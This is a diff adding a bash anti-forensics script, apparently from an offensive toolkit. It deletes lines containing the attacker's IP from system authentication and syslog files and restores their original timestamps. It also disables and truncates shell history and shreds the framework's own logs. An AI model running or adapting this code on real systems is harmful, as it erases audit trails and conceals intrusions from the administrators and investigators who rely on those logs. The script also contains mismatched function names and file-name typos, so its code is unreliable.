@@ -1,5 +1,47 @@
 #! /bin/bash
 
-LOG_PATH="/tmp/.leap_logs/stealth.txt"
+ATTACKER_IP="10.10.10.10" #Your IP Address
+LOG_FILES=("/var/log/auth.log" "/var/log/syslog" "/var/log/messages" "/var/log/secure")
 
+clean_logs(){
+	echo -e "\n[+] Commencing Selective Log Cleaning"
+
+	for log in "${LOG_FILES[@]}"; do
+		if [ -f "$log" ]; then
+			touch -r "$log" /tmp/.ref_time 2>/dev/null #Saving original time in reference for later over writing the updated time stamp of edited logs
+			sed -i "/$ATTACKER_IP/d" "$log" 2>/dev/null
+			touch -r /tmp/.ref_time "$log" 2>/dev/null #Rewriting the original timestamp
+			echo "[!] Cleaned & Timestomped: $log"
+		fi
+	done
+	rm /tmp/.ref_time 2>/dev/null
+}
+
+clean_histoy(){
+	echo -e "\n[*] Manipulating Shell History"
+	unset HISTFILE
+	export HISTSIZE=0
+	export HISTFILESIZE=0
+	if [ -f ~/.bash_history ]; then
+		touch -r ~/.bash_history /tmp/.hist_ref 2>/dev/null
+		head -n -60 ~/.bash_history > ~/.bash_history.tmp && mv ~/.bash_history.tmp ~/.bash_history
+		touch -r /tmp/.hist_ref ~/.bash_history 2>/dev/null
+		rm /tmp/.hest_ref 2>/dev/null
+		echo "[!] Removed 60 lines from .bash_history & restored timestamp."
+	fi
+}
+
+self_destruct_logs(){
+	echo -e"\n[*] Shredding Framework Logs"
+	if command -v shred >/dev/null; then
+		shred -u /tmp/.leap_logs/*.txt 2>/dev/null
+	else
+		rm -rf /tmp/.leap_logs/
+	fi
+	echo "[!] Temporary log directory destroyed"
+}
+
+clean_logs
+clean_history
+self_destruct_logs
 
